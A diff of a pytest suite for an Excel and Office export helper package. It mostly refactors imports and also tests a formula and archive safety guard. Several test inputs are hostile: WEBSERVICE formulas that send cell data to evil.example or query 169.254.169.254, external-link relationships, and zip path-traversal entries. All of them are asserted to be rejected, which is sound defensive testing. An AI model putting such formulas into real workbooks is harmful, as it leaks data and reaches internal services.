@@ -8,12 +8,21 @@ from pathlib import Path
 
 import openpyxl
 import pytest
-from sandbox_mcp import sandbox_helpers as ch
+from sandbox_mcp.sandbox_helpers import (
+    cells,
+    charts,
+    column_meaning,
+    csv_files,
+    excel_report,
+    number_text,
+    tables,
+    waterfall,
+)
 
 
 def test_excel_report_builds_styled_workbook_with_formulas_and_injection_guard(tmp_path: Path) -> None:
     out = tmp_path / "model.xlsx"
-    rep = ch.ExcelReport("Q4 Credit Summary", subtitle="Test Book")
+    rep = excel_report.ExcelReport("Q4 Credit Summary", subtitle="Test Book")
     ws = rep.add_sheet("Summary")
     rep.add_kpis(ws, [("Total Debt", 420.5, "$M"), ("Leverage", 4.1, "x")])
     hdr, end = rep.add_table(
@@ -46,7 +55,7 @@ def test_excel_report_builds_styled_workbook_with_formulas_and_injection_guard(t
 def test_excel_report_total_row_sums_products_and_recomputes_ratios(tmp_path: Path) -> None:
     """H1 regression: multiplicative formula column (=B{r}*C{r}) must SUM on total row, while % ratio recomputes."""
     out = tmp_path / "totals.xlsx"
-    rep = ch.ExcelReport("Book")
+    rep = excel_report.ExcelReport("Book")
     ws = rep.add_sheet("P/L")
     assert rep._ws("P/L") is ws
     hdr, end = rep.add_table(
@@ -73,7 +82,7 @@ def test_excel_report_handles_clean_dash_plus_na_datetime64_period_ctrl_and_grou
     import pandas as pd
 
     out = tmp_path / "edge_types.xlsx"
-    rep = ch.ExcelReport("Edge Types")
+    rep = excel_report.ExcelReport("Edge Types")
     ws = rep.add_sheet("Data")
     hdr, _ = rep.add_table(
         ws,
@@ -106,11 +115,11 @@ def test_excel_report_handles_clean_dash_plus_na_datetime64_period_ctrl_and_grou
 
 
 def test_formula_wrapper_rejects_unsafe_and_allows_quoted_display_text() -> None:
-    assert ch.Formula("SUM(A1:A5)").expr == "=SUM(A1:A5)"
-    assert ch.Formula('=IF(A1>0,"Margin call (est.)","")').expr == '=IF(A1>0,"Margin call (est.)","")'
-    assert ch.Formula("='Margin Call (Q4)'!B2").expr == "='Margin Call (Q4)'!B2"
-    assert ch.Formula("='A|B'!A1").expr == "='A|B'!A1"
-    assert ch.Formula("=SUM(Table1[Amount])").expr == "=SUM(Table1[Amount])"
+    assert cells.Formula("SUM(A1:A5)").expr == "=SUM(A1:A5)"
+    assert cells.Formula('=IF(A1>0,"Margin call (est.)","")').expr == '=IF(A1>0,"Margin call (est.)","")'
+    assert cells.Formula("='Margin Call (Q4)'!B2").expr == "='Margin Call (Q4)'!B2"
+    assert cells.Formula("='A|B'!A1").expr == "='A|B'!A1"
+    assert cells.Formula("=SUM(Table1[Amount])").expr == "=SUM(Table1[Amount])"
     for bad in (
         '=WEBSERVICE("http://169.254.169.254")',
         "='a\"b'!A1&WEBSERVICE(\"http://evil.example/\"&A1)&'c\"d'!A1",
@@ -124,21 +133,21 @@ def test_formula_wrapper_rejects_unsafe_and_allows_quoted_display_text() -> None
         '=STOCKHISTORY("AAPL",DATE(2026,1,1))',
     ):
         with pytest.raises(ValueError, match="Unsafe Excel formula"):
-            ch.Formula(bad)
+            cells.Formula(bad)
 
 
 def test_pct_and_currency_formatting_is_consistent() -> None:
-    assert ch._fmt_num(0.1, "%") == "10.0%"
-    assert ch._fmt_num(1.8, "%") == "180.0%"
-    assert ch._fmt_num(1.2, "%pts") == "1.2%"
-    assert ch._fmt_num(1.2, "%", pct_fraction=False) == "1.2%"
-    assert ch._fmt_num(-150.0, "$M") == "-$150.0M"
-    assert ch._fmt_num(-12.5, "$2") == "-$12.50"
+    assert number_text._fmt_num(0.1, "%") == "10.0%"
+    assert number_text._fmt_num(1.8, "%") == "180.0%"
+    assert number_text._fmt_num(1.2, "%pts") == "1.2%"
+    assert number_text._fmt_num(1.2, "%", pct_fraction=False) == "1.2%"
+    assert number_text._fmt_num(-150.0, "$M") == "-$150.0M"
+    assert number_text._fmt_num(-12.5, "$2") == "-$12.50"
 
 
 def test_write_excel_and_inspect_files_roundtrip(tmp_path: Path, capsys: pytest.CaptureFixture[str]) -> None:
     xlsx = tmp_path / "book.xlsx"
-    ch.write_excel(
+    excel_report.write_excel(
         str(xlsx),
         {
             "Positions": {
@@ -149,14 +158,14 @@ def test_write_excel_and_inspect_files_roundtrip(tmp_path: Path, capsys: pytest.
         },
         title="Book",
     )
-    res = ch.inspect_files(str(xlsx))
+    res = csv_files.inspect_files(str(xlsx))
     captured = capsys.readouterr().out
     assert str(xlsx) in res
     assert "Positions" in captured
     assert "Northwind" in captured
     dup_csv = tmp_path / "dup.csv"
     dup_csv.write_text("A, A\n1,2\n", encoding="utf-8")
-    dup_res = ch.inspect_files(str(dup_csv))
+    dup_res = csv_files.inspect_files(str(dup_csv))
     assert dup_res[str(dup_csv)]["cols"] == ["A", "A_2"]
 
 
@@ -164,15 +173,17 @@ def test_chart_helpers_render_pngs(tmp_path: Path) -> None:
     bar_path = tmp_path / "bar.png"
     line_path = tmp_path / "line.png"
     wf_path = tmp_path / "wf.png"
-    ch.save_bar(
+    charts.save_bar(
         str(bar_path),
         ["Q1", "Q2", "Q3"],
         {"Rev": [100, 112, 125]},
         title="Debt ($M) vs EBITDA ($M)",
         fmt="$M",
     )
-    ch.save_line(str(line_path), ["Q1", "Q2", "Q3"], {"Margin": [0.18, 0.19, 0.21]}, title="Margin", fmt="%")
-    ch.save_waterfall(
+    charts.save_line(
+        str(line_path), ["Q1", "Q2", "Q3"], {"Margin": [0.18, 0.19, 0.21]}, title="Margin", fmt="%"
+    )
+    waterfall.save_waterfall(
         str(wf_path),
         ["Start", "Add-on", "EBITDA", "End"],
         [3.5, 0.9, -0.3, 4.1],
@@ -182,7 +193,7 @@ def test_chart_helpers_render_pngs(tmp_path: Path) -> None:
     )
     for p in (bar_path, line_path, wf_path):
         assert p.is_file() and os.path.getsize(p) > 2000
-    rep = ch.ExcelReport("Charts")
+    rep = excel_report.ExcelReport("Charts")
     ws = rep.add_sheet("ChartSheet")
     before = rep._cursors[ws.title]
     rep.add_chart_image(ws, str(bar_path))
@@ -214,7 +225,7 @@ def test_recheck_regressions_sorted_df_totals_column_dicts_types_and_sheets(tmp_
     drop_false_df = df.set_index("Name", drop=False)
 
     out = tmp_path / "recheck.xlsx"
-    rep = ch.ExcelReport("Recheck")
+    rep = excel_report.ExcelReport("Recheck")
     rep.add_table(
         "Sheet",
         sorted_df,
@@ -228,9 +239,9 @@ def test_recheck_regressions_sorted_df_totals_column_dicts_types_and_sheets(tmp_
     assert [rep.wb["Sheet"].cell(row=1, column=c).value for c in range(1, 5)] == ["Name", "Debt", "Eb", "Lev"]
     assert rep.wb["Sheet"].cell(row=2, column=4).value == "=B2/C2"
 
-    cols_filt, _ = ch._tabularize(filtered_df)
+    cols_filt, _ = tables._tabularize(filtered_df)
     assert cols_filt == ["Name", "Debt", "Eb", "Lev"]
-    cols_df, _ = ch._tabularize(drop_false_df)
+    cols_df, _ = tables._tabularize(drop_false_df)
     assert cols_df == ["Name", "Debt", "Eb", "Lev"]
 
     hdr_mc, end_mc = rep.add_table(
@@ -280,7 +291,9 @@ def test_recheck_regressions_sorted_df_totals_column_dicts_types_and_sheets(tmp_
     assert ws_next.cell(row=end_sub, column=3).value is None
     assert ws_next.cell(row=end_sub, column=4).value is None
 
-    c_cols, c_rows = ch._tabularize({2023: range(2), 2024: pd.Series([10, 20]), "Arr": np.array([1.5, 2.5])})
+    c_cols, c_rows = tables._tabularize(
+        {2023: range(2), 2024: pd.Series([10, 20]), "Arr": np.array([1.5, 2.5])}
+    )
     assert c_cols == ["2023", "2024", "Arr"]
     assert c_rows == [[0, 10, 1.5], [1, 20, 2.5]]
 
@@ -300,22 +313,24 @@ def test_recheck_regressions_sorted_df_totals_column_dicts_types_and_sheets(tmp_
     rep.save(str(out))
     assert out.is_file()
 
-    assert ch._fmt_num(0.18254, "%2") == "18.25%"
-    assert ch._fmt_num(1234.567, "dec") == "1,234.57"
-    assert ch._fmt_num(1234.567, "dec1") == "1,234.6"
-    assert ch._excel_fmt("%pts") == '0.0"%"'
-    assert ch._excel_fmt("%pts0") == '0"%"'
+    assert number_text._fmt_num(0.18254, "%2") == "18.25%"
+    assert number_text._fmt_num(1234.567, "dec") == "1,234.57"
+    assert number_text._fmt_num(1234.567, "dec1") == "1,234.6"
+    assert cells._excel_fmt("%pts") == '0.0"%"'
+    assert cells._excel_fmt("%pts0") == '0"%"'
 
-    assert ch._dedupe_columns(["A", "A", "A_2"]) == ["A", "A_2", "A_2_2"]
+    assert cells._dedupe_columns(["A", "A", "A_2"]) == ["A", "A_2", "A_2_2"]
 
     tsv = tmp_path / "d.tsv"
     tsv.write_text("X\tY\n1\t2\n", encoding="utf-8")
-    assert list(ch.load_table(str(tsv), sep="\t").columns) == ["X", "Y"]
-    assert not ch.load_table(str(out), sheet=None).empty
-    assert not ch.load_table(str(out), sheet_name="Sheet").empty
+    assert list(csv_files.load_table(str(tsv), sep="\t").columns) == ["X", "Y"]
+    assert not csv_files.load_table(str(out), sheet=None).empty
+    assert not csv_files.load_table(str(out), sheet_name="Sheet").empty
 
     neg_wf = tmp_path / "neg_wf.png"
-    ch.save_waterfall(str(neg_wf), ["Start", "Loss", "End"], [10.0, -60.0, -50.0], totals=[0, -1], fmt="$M")
+    waterfall.save_waterfall(
+        str(neg_wf), ["Start", "Loss", "End"], [10.0, -60.0, -50.0], totals=[0, -1], fmt="$M"
+    )
     assert neg_wf.is_file() and os.path.getsize(neg_wf) > 2000
 
 
@@ -325,7 +340,9 @@ def test_recheck_formula_security_and_finance_parity() -> None:
     import io
     import zipfile
 
-    from sandbox_mcp import office
+    from sandbox_mcp.office.audit import xlsx_parts
+    from sandbox_mcp.office.formulas import safety
+    from sandbox_mcp.office.zip_files import parts
 
     for bad in (
         '=_xlfn.WEBSERVICE("http://169.254.169.254")',
@@ -341,8 +358,8 @@ def test_recheck_formula_security_and_finance_parity() -> None:
         "=Table1['#]&WEBSERVICE(A1)&Table1['#]",
     ):
         with pytest.raises(ValueError, match="Unsafe Excel formula"):
-            ch.Formula(bad)
-        assert not office.is_safe_excel_formula(bad), f"office allowed unsafe: {bad}"
+            cells.Formula(bad)
+        assert not safety.is_safe_excel_formula(bad), f"office allowed unsafe: {bad}"
 
     for good in (
         "=SUM(Table1[Amount])+Sheet2!B1",
@@ -362,9 +379,9 @@ def test_recheck_formula_security_and_finance_parity() -> None:
         "=_xlfn.FILTER(A1:B10,B1:B10>0)",
         "=_xlfn.LET(_xlpm.x,A1+1,_xlpm.y,_xlpm.x*2,_xlpm.y+3)",
     ):
-        assert ch.Formula(good).expr == good
-        assert office.is_safe_excel_formula(good), (
-            f"office blocked valid finance formula: {good} ({office.explain_unsafe_excel_formula(good)})"
+        assert cells.Formula(good).expr == good
+        assert safety.is_safe_excel_formula(good), (
+            f"office blocked valid finance formula: {good} ({safety.explain_unsafe_excel_formula(good)})"
         )
 
     ns = "http://schemas.openxmlformats.org/spreadsheetml/2006/main"
@@ -375,13 +392,13 @@ def test_recheck_formula_security_and_finance_parity() -> None:
         "xl/worksheets/sheet1.XML",
         "docProps/sheet1.xml",
     ):
-        viols = office._audit_xlsx_xml_formulas({part_name: evil_sheet})
+        viols = xlsx_parts._audit_xlsx_xml_formulas({part_name: evil_sheet})
         assert viols, f"XML audit missed {part_name}"
         assert viols[0].get("cell") == "A1"
         assert "WEBSERVICE" in (viols[0].get("reason") or "")
 
     wb_xml = f'<workbook xmlns="{ns}"><definedNames><definedName name="TotalDebt">Sheet1!$B$2</definedName><definedName name="Cash">Sheet1!$B$3</definedName><definedName name="NetDebt">TotalDebt-Cash</definedName></definedNames></workbook>'.encode()
-    assert office._audit_xlsx_xml_formulas({"xl/workbook.xml": wb_xml}) == []
+    assert xlsx_parts._audit_xlsx_xml_formulas({"xl/workbook.xml": wb_xml}) == []
 
     buf = io.BytesIO()
     with zipfile.ZipFile(buf, "w") as zf:
@@ -390,7 +407,7 @@ def test_recheck_formula_security_and_finance_parity() -> None:
             '<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"/>',
         )
         zf.writestr("xl/worksheets/sheet1.dat", evil_sheet)
-    assert office._audit_xlsx_xml_formulas(office._read_zip_parts(buf.getvalue()))
+    assert xlsx_parts._audit_xlsx_xml_formulas(parts._read_zip_parts(buf.getvalue()))
 
 
 def test_final_recheck_regressions_binary_parts_large_export_rels_dates_and_formulas(tmp_path: Path) -> None:
@@ -402,7 +419,10 @@ def test_final_recheck_regressions_binary_parts_large_export_rels_dates_and_form
     from datetime import datetime
 
     import pandas as pd
-    from sandbox_mcp import office
+    from sandbox_mcp.office.audit import xlsx_parts
+    from sandbox_mcp.office.formulas import safety, tokens
+    from sandbox_mcp.office.sanitizing import parts as office_parts
+    from sandbox_mcp.office.zip_files import parts
 
     ct_bin = (
         b'<?xml version="1.0" encoding="UTF-8"?>'
@@ -414,7 +434,7 @@ def test_final_recheck_regressions_binary_parts_large_export_rels_dates_and_form
     )
     ok_sheet = b'<worksheet xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"><sheetData><row r="1"><c r="A1"><f>SUM(B1:B5)</f></c></row></sheetData></worksheet>'
     assert (
-        office._audit_xlsx_xml_formulas(
+        xlsx_parts._audit_xlsx_xml_formulas(
             {
                 "[Content_Types].xml": ct_bin,
                 "xl/printerSettings/printerSettings1.bin": b"\x00\x01\x02\xffbinary-printer-blob",
@@ -427,9 +447,9 @@ def test_final_recheck_regressions_binary_parts_large_export_rels_dates_and_form
 
     big_path = tmp_path / "big20k.xlsx"
     big_df = pd.DataFrame({"A": range(20_000), "B": [1.5] * 20_000, "C": [2.5] * 20_000, "D": [3.5] * 20_000})
-    ch.write_excel(str(big_path), {"Big": big_df})
+    excel_report.write_excel(str(big_path), {"Big": big_df})
     big_bytes = big_path.read_bytes()
-    big_parts = office._read_zip_parts(
+    big_parts = parts._read_zip_parts(
         big_bytes,
         max_input_bytes=100_000_000,
         max_entries=10_000,
@@ -437,28 +457,28 @@ def test_final_recheck_regressions_binary_parts_large_export_rels_dates_and_form
         max_total_bytes=250_000_000,
         max_ratio=1_000,
     )
-    assert office._audit_xlsx_xml_formulas(big_parts) == []
+    assert xlsx_parts._audit_xlsx_xml_formulas(big_parts) == []
 
     ns = "http://schemas.openxmlformats.org/spreadsheetml/2006/main"
     evil_sheet = f'<worksheet xmlns="{ns}"><sheetData><row r="1"><c r="A1"><f>WEBSERVICE("https://evil.example/"&amp;A2)</f></c></row></sheetData></worksheet>'.encode()
-    assert office._audit_xlsx_xml_formulas({"xl/s.rels": evil_sheet})
+    assert xlsx_parts._audit_xlsx_xml_formulas({"xl/s.rels": evil_sheet})
     ext_rels = (
         b'<?xml version="1.0" encoding="UTF-8"?>'
         b'<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
         b'<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/externalLinkPath" Target="https://evil.example/x.xlsx" TargetMode="External"/>'
         b"</Relationships>"
     )
-    assert office._sanitize_ooxml_parts({"xl/_rels/workbook.xml.RELS": ext_rels})
+    assert office_parts._sanitize_ooxml_parts({"xl/_rels/workbook.xml.RELS": ext_rels})
     trav_buf = io.BytesIO()
     with zipfile.ZipFile(trav_buf, "w") as zf:
         zf.writestr("../evil.txt", "boom")
     with pytest.raises(ValueError, match="unsafe path"):
-        office._read_zip_parts(trav_buf.getvalue(), max_input_bytes=100_000_000)
+        parts._read_zip_parts(trav_buf.getvalue(), max_input_bytes=100_000_000)
 
     d_df = pd.DataFrame(
         {"d": pd.to_datetime(["2026-01-01", "2026-02-01"]), "td": pd.to_timedelta(["1 days", "2 days"])}
     )
-    rep = ch.ExcelReport("Types")
+    rep = excel_report.ExcelReport("Types")
     ws = rep.add_sheet("T\x00\x0b1")
     hdr, _ = rep.add_table(ws, {"d": d_df["d"].values, "td": d_df["td"].values})
     assert ws.cell(row=hdr + 1, column=1).value == datetime(2026, 1, 1, 0, 0)
@@ -467,7 +487,7 @@ def test_final_recheck_regressions_binary_parts_large_export_rels_dates_and_form
     mi_df = pd.DataFrame(
         {"Fund": ["F1", "F2"], "Name": ["A", "B"], "Debt": [30.0, 60.0], "Eb": [10.0, 20.0]}
     ).set_index(["Fund", "Name"], drop=False)
-    mi_cols, _ = ch._tabularize(mi_df)
+    mi_cols, _ = tables._tabularize(mi_df)
     assert mi_cols == ["Fund", "Name", "Debt", "Eb"]
 
     long_expr = "=" + "+".join(["A1"] * 1_600)
@@ -483,13 +503,13 @@ def test_final_recheck_regressions_binary_parts_large_export_rels_dates_and_form
         "=NETWORKDAYS.INTL(A1,B1,1)",
         long_expr,
     ):
-        assert ch.Formula(good).expr == good
-        assert office.is_safe_excel_formula(good), (
-            f"blocked: {good[:60]} ({office.explain_unsafe_excel_formula(good)})"
+        assert cells.Formula(good).expr == good
+        assert safety.is_safe_excel_formula(good), (
+            f"blocked: {good[:60]} ({safety.explain_unsafe_excel_formula(good)})"
         )
-    assert office.is_safe_excel_formula("Sheet1!#REF!", require_leading_equals=False)
-    assert office._normalize_xlfn_formula("=FILTER(A1:A5,A1:A5>0)") == "=_xlfn._xlws.FILTER(A1:A5,A1:A5>0)"
-    assert office._normalize_xlfn_formula("=NETWORKDAYS.INTL(A1,B1,1)") == "=NETWORKDAYS.INTL(A1,B1,1)"
+    assert safety.is_safe_excel_formula("Sheet1!#REF!", require_leading_equals=False)
+    assert tokens._normalize_xlfn_formula("=FILTER(A1:A5,A1:A5>0)") == "=_xlfn._xlws.FILTER(A1:A5,A1:A5>0)"
+    assert tokens._normalize_xlfn_formula("=NETWORKDAYS.INTL(A1,B1,1)") == "=NETWORKDAYS.INTL(A1,B1,1)"
 
     hdr_m5, end_m5 = rep.add_table(
         ws,
@@ -505,11 +525,11 @@ def test_final_recheck_regressions_binary_parts_large_export_rels_dates_and_form
     assert ws.cell(row=end_m5, column=3).value is None
     assert ws.cell(row=end_m5, column=4).value is None
 
-    vc_cols, vc_rows = ch._tabularize(pd.Series(["a", "b", "a"]).value_counts())
+    vc_cols, vc_rows = tables._tabularize(pd.Series(["a", "b", "a"]).value_counts())
     assert len(vc_cols) == 2 and len(vc_rows) == 2
     circ: dict[str, object] = {}
     circ["self"] = circ
-    assert isinstance(ch._safe_cell_value(circ), str)
+    assert isinstance(cells._safe_cell_value(circ), str)
 
 
 def test_v3_audit_regressions_export_limits_csv_prefix_xlsb_xlfn_sheetnames_and_pptx_charts(tmp_path):
@@ -523,13 +543,17 @@ def test_v3_audit_regressions_export_limits_csv_prefix_xlsb_xlfn_sheetnames_and_
     import zipfile
 
     import pandas as pd
-    from sandbox_mcp import office
-    from sandbox_mcp.server import _is_zip_bytes, _scan_payload
+    from sandbox_mcp.export_checks.file_kinds import _is_zip_bytes
+    from sandbox_mcp.export_checks.zip_xml import _scan_payload
+    from sandbox_mcp.office.audit import xlsx_parts
+    from sandbox_mcp.office.formulas import safety
+    from sandbox_mcp.office.sanitizing import parts as office_parts
+    from sandbox_mcp.office.zip_files import parts
 
     rng = random.Random(42)
     big_path = tmp_path / "rand18k.xlsx"
     big_df = pd.DataFrame({f"C{i}": [rng.random() for _ in range(18_000)] for i in range(12)})
-    ch.write_excel(str(big_path), {"Data": big_df})
+    excel_report.write_excel(str(big_path), {"Data": big_df})
     big_bytes = big_path.read_bytes()
     with zipfile.ZipFile(io.BytesIO(big_bytes)) as zf:
         max_entry = max(i.file_size for i in zf.infolist())
@@ -554,7 +578,7 @@ def test_v3_audit_regressions_export_limits_csv_prefix_xlsb_xlfn_sheetnames_and_
     prefixed = b"\x00" + good_buf.getvalue()
     assert _is_zip_bytes(prefixed)
     with pytest.raises(ValueError, match="corrupt or unreadable"):
-        office._read_zip_parts(prefixed, max_input_bytes=100_000_000)
+        parts._read_zip_parts(prefixed, max_input_bytes=100_000_000)
 
     xlsb_ct = (
         b'<?xml version="1.0" encoding="UTF-8"?>'
@@ -584,16 +608,16 @@ def test_v3_audit_regressions_export_limits_csv_prefix_xlsb_xlfn_sheetnames_and_
         "xl/workbook.bin": b"\x83\x00\x01\x02biff12-wb",
         "xl/worksheets/sheet1.bin": b"\x81\x00\x03\x04biff12-sheet",
     }
-    assert office._sanitize_ooxml_parts(dict(xlsb_parts)) == []
-    assert office._audit_xlsx_xml_formulas(xlsb_parts) != []
-    assert office._audit_xlsx_xml_formulas(xlsb_parts, allow_binary_spreadsheet_parts=True) == []
+    assert office_parts._sanitize_ooxml_parts(dict(xlsb_parts)) == []
+    assert xlsx_parts._audit_xlsx_xml_formulas(xlsb_parts) != []
+    assert xlsx_parts._audit_xlsx_xml_formulas(xlsb_parts, allow_binary_spreadsheet_parts=True) == []
 
-    assert ch.Formula("=XLOOKUP(A2,A:A,B:B)").expr == "=_xlfn.XLOOKUP(A2,A:A,B:B)"
-    assert ch.Formula("=STDEV.S(B2:B10)").expr == "=_xlfn.STDEV.S(B2:B10)"
-    assert ch.Formula("=FILTER(A2:B10,B2:B10>0)").expr == "=_xlfn._xlws.FILTER(A2:B10,B2:B10>0)"
-    assert ch.Formula("=SUM(B2:B10)").expr == "=SUM(B2:B10)"
+    assert cells.Formula("=XLOOKUP(A2,A:A,B:B)").expr == "=_xlfn.XLOOKUP(A2,A:A,B:B)"
+    assert cells.Formula("=STDEV.S(B2:B10)").expr == "=_xlfn.STDEV.S(B2:B10)"
+    assert cells.Formula("=FILTER(A2:B10,B2:B10>0)").expr == "=_xlfn._xlws.FILTER(A2:B10,B2:B10>0)"
+    assert cells.Formula("=SUM(B2:B10)").expr == "=SUM(B2:B10)"
 
-    rep = ch.ExcelReport("Funds")
+    rep = excel_report.ExcelReport("Funds")
     ws1 = rep.add_sheet("Northwind Credit Opportunities Fund II LP - Class A")
     ws2 = rep.add_sheet("Northwind Credit Opportunities Fund II LP - Class B")
     ws3 = rep.add_sheet("Northwind Credit Opportunities Fund II LP - Class C")
@@ -602,7 +626,7 @@ def test_v3_audit_regressions_export_limits_csv_prefix_xlsb_xlfn_sheetnames_and_
     assert ws1.title != ws2.title != ws3.title
 
     chart_xlsx_path = tmp_path / "chart_embed.xlsx"
-    ch.write_excel(str(chart_xlsx_path), {"Chart": [{"Cat": "A", "Val": 10}]})
+    excel_report.write_excel(str(chart_xlsx_path), {"Chart": [{"Cat": "A", "Val": 10}]})
     pptx_chart_rels = (
         b'<?xml version="1.0" encoding="UTF-8"?>'
         b'<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
@@ -615,22 +639,22 @@ def test_v3_audit_regressions_export_limits_csv_prefix_xlsb_xlfn_sheetnames_and_
         "ppt/charts/_rels/chart1.xml.rels": pptx_chart_rels,
         "ppt/embeddings/Microsoft_Excel_Sheet1.xlsx": chart_xlsx_path.read_bytes(),
     }
-    assert office._sanitize_ooxml_parts(dict(pptx_parts), allow_chart_xlsx_embeddings=True) == []
+    assert office_parts._sanitize_ooxml_parts(dict(pptx_parts), allow_chart_xlsx_embeddings=True) == []
     pptx_ole = dict(pptx_parts)
     pptx_ole["ppt/embeddings/oleObject1.bin"] = b"OLE"
-    assert office._sanitize_ooxml_parts(pptx_ole, allow_chart_xlsx_embeddings=True)
+    assert office_parts._sanitize_ooxml_parts(pptx_ole, allow_chart_xlsx_embeddings=True)
 
     td_s = pd.to_timedelta(["1 days", "2 days"])
-    assert ch._safe_cell_value(td_s.values[0]) == "1 days 00:00:00"
-    assert ch._is_ratio_format(r"0.0\x")
-    assert ch._is_ratio_format("0.0 x")
+    assert cells._safe_cell_value(td_s.values[0]) == "1 days 00:00:00"
+    assert column_meaning._is_ratio_format(r"0.0\x")
+    assert column_meaning._is_ratio_format("0.0 x")
 
     dup_buf = io.BytesIO()
     with zipfile.ZipFile(dup_buf, "w") as zf:
         zf.writestr("xl/worksheets/sheet1.xml", "evil")
         zf.writestr("xl/worksheets/sheet1.xml", "clean")
     with pytest.raises(ValueError, match="duplicate entry"):
-        office._read_zip_parts(dup_buf.getvalue(), max_input_bytes=100_000_000)
+        parts._read_zip_parts(dup_buf.getvalue(), max_input_bytes=100_000_000)
 
     utf16be_evil = '<worksheet xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"><sheetData><row r="1"><c r="A1"><f>WEBSERVICE("http://evil.example")</f></c></row></sheetData></worksheet>'.encode(
         "utf-16-be"
@@ -640,7 +664,7 @@ def test_v3_audit_regressions_export_limits_csv_prefix_xlsb_xlfn_sheetnames_and_
         b'<Override PartName="/xl/s%31.dat" ContentType="application/vnd.openxmlformats-officedocument.spreadsheetml.worksheet+xml"/>'
         b"</Types>"
     )
-    assert office._audit_xlsx_xml_formulas({"[Content_Types].xml": enc_ct, "xl/s1.dat": utf16be_evil})
+    assert xlsx_parts._audit_xlsx_xml_formulas({"[Content_Types].xml": enc_ct, "xl/s1.dat": utf16be_evil})
 
     for good_low in (
         "=SUM(B2#)",
@@ -653,8 +677,8 @@ def test_v3_audit_regressions_export_limits_csv_prefix_xlsb_xlfn_sheetnames_and_
         "=CONFIDENCE.NORM(0.05,1.2,100)+COUPDAYSNC(A1,B1,2,0)",
         '=ADDRESS(1,1)+GETPIVOTDATA("Sales",A1)',
     ):
-        assert office.is_safe_excel_formula(good_low), (
-            f"blocked: {good_low} ({office.explain_unsafe_excel_formula(good_low)})"
+        assert safety.is_safe_excel_formula(good_low), (
+            f"blocked: {good_low} ({safety.explain_unsafe_excel_formula(good_low)})"
         )
 
 
@@ -664,9 +688,10 @@ def test_v4_audit_sheet_aliases_dynamic_arrays_ratios_and_validator(tmp_path: Pa
     0.0\" x\" / 0.0\\ \\x ratio formats, and rejecting B2##."""
     import zipfile
 
-    from sandbox_mcp import office
+    from sandbox_mcp.office.audit import archives
+    from sandbox_mcp.office.formulas import safety, tokens
 
-    rep = ch.ExcelReport("Funds")
+    rep = excel_report.ExcelReport("Funds")
     name_a = "Northwind Credit Opportunities Fund II LP - Class A"
     name_b = "Northwind Credit Opportunities Fund II LP - Class B"
     name_c = "Northwind Credit Opportunities Fund II LP - Class C"
@@ -685,24 +710,26 @@ def test_v4_audit_sheet_aliases_dynamic_arrays_ratios_and_validator(tmp_path: Pa
     assert ws_c is not ws_a and ws_c is not ws_b
     assert any(cell.value == "C-Only" for row in ws_c.iter_rows() for cell in row)
 
-    assert ch.Formula("=SUM(B2#)").expr == "=SUM(_xlfn.ANCHORARRAY(B2))"
-    assert ch.Formula("=SUM('Q4 Data'!$B$2#)").expr == "=SUM(_xlfn.ANCHORARRAY('Q4 Data'!$B$2))"
-    assert ch.Formula("=LET(x,A1+1,y,x*2,y+3)").expr == "=_xlfn.LET(_xlpm.x,A1+1,_xlpm.y,_xlpm.x*2,_xlpm.y+3)"
+    assert cells.Formula("=SUM(B2#)").expr == "=SUM(_xlfn.ANCHORARRAY(B2))"
+    assert cells.Formula("=SUM('Q4 Data'!$B$2#)").expr == "=SUM(_xlfn.ANCHORARRAY('Q4 Data'!$B$2))"
     assert (
-        ch.Formula("=LET(x,10,LET(y,x+1,x+y))").expr
+        cells.Formula("=LET(x,A1+1,y,x*2,y+3)").expr == "=_xlfn.LET(_xlpm.x,A1+1,_xlpm.y,_xlpm.x*2,_xlpm.y+3)"
+    )
+    assert (
+        cells.Formula("=LET(x,10,LET(y,x+1,x+y))").expr
         == "=_xlfn.LET(_xlpm.x,10,_xlfn.LET(_xlpm.y,_xlpm.x+1,_xlpm.x+_xlpm.y))"
     )
-    assert ch.Formula("=_xlfn.LET(_xlpm.x,A1+1,_xlpm.x*2)").expr == "=_xlfn.LET(_xlpm.x,A1+1,_xlpm.x*2)"
-    assert ch.Formula("=ISO.CEILING(A1,5)").expr == "=ISO.CEILING(A1,5)"
-    assert office._normalize_xlfn_formula("=ISO.CEILING(A1,5)") == "=ISO.CEILING(A1,5)"
-    assert office.is_safe_excel_formula("=_xlfn.LET(_xlpm.x,A1+1,_xlpm.y,_xlpm.x*2,_xlpm.y+3)")
-    assert not office.is_safe_excel_formula("=_xlpm.unbound+1")
-    assert not office.is_safe_excel_formula("=SUM(B2##)")
+    assert cells.Formula("=_xlfn.LET(_xlpm.x,A1+1,_xlpm.x*2)").expr == "=_xlfn.LET(_xlpm.x,A1+1,_xlpm.x*2)"
+    assert cells.Formula("=ISO.CEILING(A1,5)").expr == "=ISO.CEILING(A1,5)"
+    assert tokens._normalize_xlfn_formula("=ISO.CEILING(A1,5)") == "=ISO.CEILING(A1,5)"
+    assert safety.is_safe_excel_formula("=_xlfn.LET(_xlpm.x,A1+1,_xlpm.y,_xlpm.x*2,_xlpm.y+3)")
+    assert not safety.is_safe_excel_formula("=_xlpm.unbound+1")
+    assert not safety.is_safe_excel_formula("=SUM(B2##)")
     with pytest.raises(ValueError, match="Unsafe Excel formula"):
-        ch.Formula("=SUM(B2##)")
+        cells.Formula("=SUM(B2##)")
 
     da_path = tmp_path / "dynamic_arrays.xlsx"
-    da_rep = ch.ExcelReport("DA")
+    da_rep = excel_report.ExcelReport("DA")
     da_ws = da_rep.add_sheet("Model")
     da_rep.add_table(
         da_ws,
@@ -727,11 +754,11 @@ def test_v4_audit_sheet_aliases_dynamic_arrays_ratios_and_validator(tmp_path: Pa
         assert b"_xlfn._xlws.FILTER" in s1_xml
         assert b"_xlfn._xlws.SORT" in s1_xml
         assert b"_xlfn.LET(_xlpm.x," in s1_xml
-    assert office.audit_ooxml_zip_stream(da_bytes, expect_ooxml=True) is None
+    assert archives.audit_ooxml_zip_stream(da_bytes, expect_ooxml=True) is None
 
-    assert ch._is_ratio_format('0.0" x"')
-    assert ch._is_ratio_format(r"0.0\ \x")
-    assert not ch._is_ratio_format('0.0 "boxes"')
+    assert column_meaning._is_ratio_format('0.0" x"')
+    assert column_meaning._is_ratio_format(r"0.0\ \x")
+    assert not column_meaning._is_ratio_format('0.0 "boxes"')
